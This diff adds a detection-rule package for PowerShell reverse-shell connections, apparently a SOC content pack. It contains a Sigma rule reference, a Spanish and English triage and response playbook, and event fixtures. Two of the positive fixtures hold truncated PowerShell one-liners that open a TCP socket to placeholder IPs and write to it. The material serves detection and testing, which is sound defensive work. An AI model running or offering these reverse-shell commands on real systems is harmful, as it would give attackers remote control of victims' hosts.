@@ -1,0 +1,133 @@
+{
+  "rule": {
+    "id": "edc2f8ae-2412-4dfd-b9d5-0c57727e70be",
+    "title": "Potential Powershell ReverseShell Connection",
+    "level": "high",
+    "status": "stable",
+    "author": "FPT.EagleEye, wagga, Nasreddine Bencherchali (Nextron Systems)",
+    "path": "windows/process_creation/proc_creation_win_powershell_reverse_shell_connection.yml",
+    "url": "https://github.com/SigmaHQ/sigma/blob/05d1031f537e830b76da53bae2400c5814c89165/rules/windows/process_creation/proc_creation_win_powershell_reverse_shell_connection.yml",
+    "license": "DRL-1.1",
+    "techniques": [
+      "T1059.001"
+    ],
+    "folder": "rules"
+  },
+  "playbook": {
+    "es": {
+      "summary": "Se ejecutó PowerShell con una línea de comandos que crea un objeto Net.Sockets.TCPClient, obtiene su stream y escribe datos en él. Es el patrón típico de una reverse shell en una sola línea, como Invoke-PowerShellTcpOneLine de Nishang.",
+      "what_it_detects": "La creación de procesos powershell.exe o pwsh.exe (por Image o por OriginalFileName) cuyo CommandLine contiene ' Net.Sockets.TCPClient', '.GetStream(' y '.Write(' al mismo tiempo.",
+      "why_it_matters": "Un socket TCP con lectura y escritura dentro de PowerShell puede darle a un atacante una consola interactiva remota sin binarios adicionales (ATT&CK T1059.001, PowerShell). Este patrón se ha observado tras la explotación de servidores Exchange.",
+      "triage_steps": [
+        "Lea el CommandLine completo y extraiga la IP o el dominio y el puerto pasados a TCPClient; revise si hay iex, Invoke-Expression u ofuscación.",
+        "Revise el ParentImage: w3wp.exe, servicios de Exchange, Office o cmd.exe lanzado desde un servicio web indican explotación.",
+        "Correlacione la conexión saliente del mismo host hacia esa IP y puerto en los logs de firewall, proxy o EDR en una ventana de +/- 15 minutos.",
+        "Consulte la reputación del destino y verifique si es un rango interno, un servicio de monitoreo conocido o una IP externa sin relación con la organización.",
+        "Enumere los procesos hijos del PowerShell y la actividad del mismo host en +/- 15 minutos: whoami, net, descargas, webshells o tareas programadas nuevas.",
+        "Revise el usuario del proceso y las alertas previas del mismo host y usuario."
+      ],
+      "false_positives": [
+        "Scripts administrativos poco comunes que abren un socket TCP para probar conectividad y envían datos de prueba a un servicio interno.",
+        "Herramientas de monitoreo o pruebas de integración que hablan protocolos de texto (SMTP, syslog) mediante TCPClient.",
+        "Ejercicios autorizados de pentest o red team; confirme el alcance y el horario con el equipo responsable."
+      ],
+      "response_steps": [
+        "Confirme la actividad con el dueño del sistema o del script antes de actuar; si no está autorizada, trátela como incidente.",
+        "Aísle el endpoint desde el EDR y bloquee la IP y el puerto de destino en el perímetro.",
+        "Termine el proceso de PowerShell después de preservar evidencia: memoria, árbol de procesos y logs de PowerShell (4104).",
+        "Busque el vector inicial, como webshells en IIS o Exchange, y mecanismos de persistencia; elimínelos tras validarlos.",
+        "Restablezca las credenciales usadas en el host y busque el mismo destino en otros equipos.",
+        "Restaure el servicio desde un estado limpio y aplique los parches pendientes."
+      ],
+      "severity_rationale": "El nivel high es adecuado porque combinar TCPClient, GetStream y Write en una línea de comandos casi siempre indica una shell remota, y los usos legítimos son raros."
+    },
+    "en": {
+      "summary": "PowerShell ran with a command line that creates a Net.Sockets.TCPClient, opens its stream and writes data to it. This is the classic one-line reverse shell pattern, as in Nishang's Invoke-PowerShellTcpOneLine.",
+      "what_it_detects": "Process creation of powershell.exe or pwsh.exe (matched by Image or OriginalFileName) whose CommandLine contains all three of ' Net.Sockets.TCPClient', '.GetStream(' and '.Write('.",
+      "why_it_matters": "A read/write TCP socket inside PowerShell can give an attacker a remote interactive shell without extra binaries (ATT&CK T1059.001, PowerShell). This pattern has been seen after Exchange server exploitation.",
+      "triage_steps": [
+        "Read the full CommandLine and extract the host or IP and port passed to TCPClient; look for iex, Invoke-Expression or obfuscation.",
+        "Check ParentImage: w3wp.exe, Exchange services, Office apps or cmd.exe spawned by a web service point to exploitation.",
+        "Correlate the outbound connection from the same host to that IP and port in firewall, proxy or EDR logs within +/- 15 minutes.",
+        "Check the destination's reputation: internal range, known monitoring service, or an external IP unrelated to the organization.",
+        "List child processes and same-host activity within +/- 15 minutes: whoami, net, downloads, webshells, new scheduled tasks.",
+        "Review the process user and earlier alerts for the same host and user."
+      ],
+      "false_positives": [
+        "Rare admin scripts that open a TCP socket to test connectivity and send test data to an internal service.",
+        "Monitoring tools or integration tests that speak text protocols (SMTP, syslog) through TCPClient.",
+        "Authorized penetration tests or red team exercises; confirm scope and timing with the owning team."
+      ],
+      "response_steps": [
+        "Confirm with the system or script owner before acting; if it is not authorized, treat it as an incident.",
+        "Isolate the endpoint through EDR and block the destination IP and port at the perimeter.",
+        "Kill the PowerShell process after preserving evidence: memory, process tree and PowerShell logs (4104).",
+        "Find the initial vector, such as IIS or Exchange webshells, and persistence; remove them after validation.",
+        "Reset credentials used on the host and hunt for the same destination on other machines.",
+        "Restore service from a clean state and apply pending patches."
+      ],
+      "severity_rationale": "High fits because TCPClient, GetStream and Write together on one command line almost always mean a remote shell, and legitimate use is rare."
+    }
+  },
+  "fixtures": {
+    "positive": [
+      {
+        "description": "Nishang-style one-liner launched by IIS worker process (Exchange exploitation pattern), truncated payload",
+        "event": {
+          "EventID": 1,
+          "Computer": "EXCH-01.andes.example.com",
+          "User": "NT AUTHORITY\\SYSTEM",
+          "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+          "OriginalFileName": "PowerShell.EXE",
+          "ParentImage": "C:\\Windows\\System32\\inetsrv\\w3wp.exe",
+          "CommandLine": "powershell.exe -nop -c \"$client = New-Object Net.Sockets.TCPClient('192.0.2.45',4444);$stream = $client.GetStream();$b = [text.encoding]::ASCII.GetBytes('PS> ');$stream.Write($b,0,$b.Length)\""
+        }
+      },
+      {
+        "description": "PowerShell 7 (pwsh.exe) opening a socket to an external IP and writing to the stream",
+        "event": {
+          "EventID": 1,
+          "Computer": "WS-0142",
+          "User": "ANDES\\jperez",
+          "Image": "C:\\Program Files\\PowerShell\\7\\pwsh.exe",
+          "OriginalFileName": "pwsh.dll",
+          "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+          "CommandLine": "\"C:\\Program Files\\PowerShell\\7\\pwsh.exe\" -w hidden -c \"$c = New-Object Net.Sockets.TCPClient('203.0.113.20',443);$s = $c.GetStream();$s.Write([byte[]](72,73),0,2)\""
+        }
+      }
+    ],
+    "negative": [
+      {
+        "description": "Admin connectivity check with TCPClient that never calls GetStream or Write",
+        "event": {
+          "EventID": 1,
+          "Computer": "WS-0142",
+          "User": "ANDES\\admin.mrios",
+          "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+          "OriginalFileName": "PowerShell.EXE",
+          "ParentImage": "C:\\Windows\\explorer.exe",
+          "CommandLine": "powershell.exe -c \"$t = New-Object Net.Sockets.TCPClient('intranet.example.com',443); $t.Connected; $t.Close()\""
+        }
+      },
+      {
+        "description": "Same socket logic but run by a non-PowerShell host process, so selection_img does not match",
+        "event": {
+          "EventID": 1,
+          "Computer": "APP-03",
+          "User": "ANDES\\svc_monitor",
+          "Image": "C:\\Program Files\\Monitor\\agent.exe",
+          "OriginalFileName": "agent.exe",
+          "ParentImage": "C:\\Windows\\System32\\services.exe",
+          "CommandLine": "agent.exe --script \"New-Object Net.Sockets.TCPClient('198.51.100.7',514); $s.GetStream(); $s.Write()\""
+        }
+      }
+    ]
+  },
+  "generated": {
+    "tool": "content-pack/1",
+    "model": "claude-opus-5-5",
+    "at": "2026-12-02T19:01:10+00:00",
+    "review": "unreviewed",
+    "notice": "AI-generated content. Review it before relying on it. Fixtures are validated by Centinela's engine in session S7."
+  }
+}
